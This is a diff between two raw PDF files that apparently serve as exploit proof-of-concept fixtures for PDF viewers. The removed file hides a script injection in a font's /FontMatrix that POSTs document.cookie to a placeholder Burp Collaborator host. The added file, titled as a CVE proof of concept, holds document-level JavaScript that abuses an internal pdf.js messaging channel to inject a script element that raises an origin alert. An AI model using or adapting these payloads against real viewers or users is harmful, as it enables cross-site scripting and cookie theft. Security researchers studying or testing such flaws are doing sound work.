@@ -1,157 +1,92 @@
-
-%PDF-1.4
-%DUMMY
-8 0 obj
-<<
-/PatternType 2
-/Shading<<
-  /Function<<
-    /Domain[0 1]
-    /C0[0 0 1]
-    /C1[1 0.6 0]
-    /N 1
-    /FunctionType 2
-  >>
-  /ShadingType 2
-  /Coords[46 400 537 400]
-  /Extend[false false]
-  /ColorSpace/DeviceRGB
->>
-/Type/Pattern
->>
-endobj
-5 0 obj
-<<
-/Widths[573 0 582 0 548 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 573 0 573 0 341]
-/Type/Font
-/BaseFont/PAXEKO+SourceSansPro-Bold
-/LastChar 102
-/Encoding/WinAnsiEncoding
-/FontMatrix [0.1 0 0 0.1 0 (1\);
-fetch\('https://burp_suite_Collaborators——server/', {method: 'POST', mode: 'no-cors', body: document.cookie}\)
-//)]
-/Subtype/Type1
-/FirstChar 65
-/FontDescriptor 9 0 R
->>
+%PDF-1.7
+%忏嫌
+1 0 obj
+<< /Type /Catalog /Pages 2 0 R /AcroForm 14 0 R /Names << /JavaScript 15 0 R >> >>
 endobj
 2 0 obj
-<<
-/Kids[3 0 R]
-/Type/Pages
-/Count 1
->>
+<< /Type /Pages /Kids [13 0 R 14 0 R 15 0 R 16 0 R 17 0 R 18 0 R 19 0 R 20 0 R 21 0 R 22 0 R] /Count 10 >>
 endobj
-9 0 obj
-<<
-/Type/FontDescriptor
-/ItalicAngle 0
-/Ascent 751
-/FontBBox[-6 -12 579 713]
-/FontName/PAXEKO+SourceSansPro-Bold
-/StemV 100
-/CapHeight 713
-/Flags 32
-/FontFile3 10 0 R
-/Descent -173
-/MissingWidth 250
->>
+13 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Annots [30 0 R] >>
 endobj
-6 0 obj
-<<
-/Length 128
->>
-stream
-47 379 489 230 re S
-/Pattern cs
-BT
-  50 500 Td
-  117 TL
-  /F1 150 Tf
-  /P1 scn
-  (AbCdEf) Tj
-  /P2 scn
-  (AbCdEf) '
-ET
-endstream
+14 0 obj
+<< /Fields [30 0 R] /DA (Helvetica 0 Tf 0 g) >>
 endobj
-3 0 obj
-<<
-/Type/Page
-/Resources 4 0 R
-/Contents 6 0 R
-/Parent 2 0 R
-/MediaBox[0 0 595.2756 841.8898]
->>
+15 0 obj
+<< /Names [(Open) 16 0 R] >>
 endobj
-10 0 obj
-<<
-/Length 800
-/Subtype/Type2
->>
-stream
-
-endstream
+16 0 obj
+<< /S /JavaScript /JS (try{var P="alert\('PWNED origin='+location.origin\)";var raw=console.valueOf\(\);raw._send\({id:"pdfjs_internal_editor_9001",annotationType:15,pageIndex:9,isClone:true,popupRef:true,rotation:0,thickness:2,opacity:1,color:[255,0,0],rect:[90,620,320,680],paths:{lines:null,points:[[100,630,260,660]]},comment:"c",richText:{str:"c",html:{name:"div",attributes:{class:["f"]},children:[{name:"script",attributes:{},value:P}]}}}\);app.activeDocs[0].pageNum=9;raw._send\({command:"zoom",value:1.15}\);raw._send\({command:"zoom",value:1.2}\);raw._send\({command:"page-num",value:9}\);}catch\(e\){}) >>
 endobj
-7 0 obj
-<<
-/PatternType 1
-/Matrix[1 0 0 1 50 0]
-/Length 58
-/TilingType 1
-/BBox[0 0 16 16]
-/YStep 16
-/PaintType 1
-/Resources<<
->>
-/XStep 16
->>
-stream
-0.65 g
-0 0 16 16 re f
-0.15 g
-0 0 8 8 re f
-8 8 8 8 re f
-endstream
+17 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
 endobj
-4 0 obj
-<<
-/Pattern<<
-  /P1 7 0 R
-  /P2 8 0 R
->>
-/Font<<
-  /F1 5 0 R
->>
->>
+18 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
 endobj
-1 0 obj
-<<
-/Pages 2 0 R
-/Type/Catalog
-/OpenAction[3 0 R /Fit]
->>
+19 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
 endobj
-
+20 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
+endobj
+21 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
+endobj
+22 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>
+endobj
+30 0 obj
+<< /Type /Annot /Subtype /Widget /Rect [72 700 300 720] /FT /Tx /T (bridge) /V () /F 4 >>
+endobj
+40 0 obj
+<< /Title (CVE-2026-16633 PoC 1796907158587340) /Producer (gen_poc.py) >>
+endobj
 xref
-0 11
-0000000000 65535 f
-0000002260 00000 n
-0000000522 00000 n
-0000000973 00000 n
-0000002178 00000 n
-0000000266 00000 n
-0000000794 00000 n
-0000001953 00000 n
-0000000015 00000 n
-0000000577 00000 n
-0000001085 00000 n
+0 41
+0000000000 65535 f 
+0000000015 00000 n 
+0000000113 00000 n 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000235 00000 n 
+0000000324 00000 n 
+0000000388 00000 n 
+0000000433 00000 n 
+0000001066 00000 n 
+0000001138 00000 n 
+0000001210 00000 n 
+0000001282 00000 n 
+0000001354 00000 n 
+0000001426 00000 n 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000001498 00000 n 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000000000 65535 f 
+0000001604 00000 n 
 trailer
-<<
-/ID[(DUMMY) (DUMMY)]
-/Root 1 0 R
-/Size 11
->>
+<< /Size 41 /Root 1 0 R /Info 40 0 R /ID [<D1796907158587340FF> <D1796907158587340FE>] >>
 startxref
-2333
+1694
 %%EOF
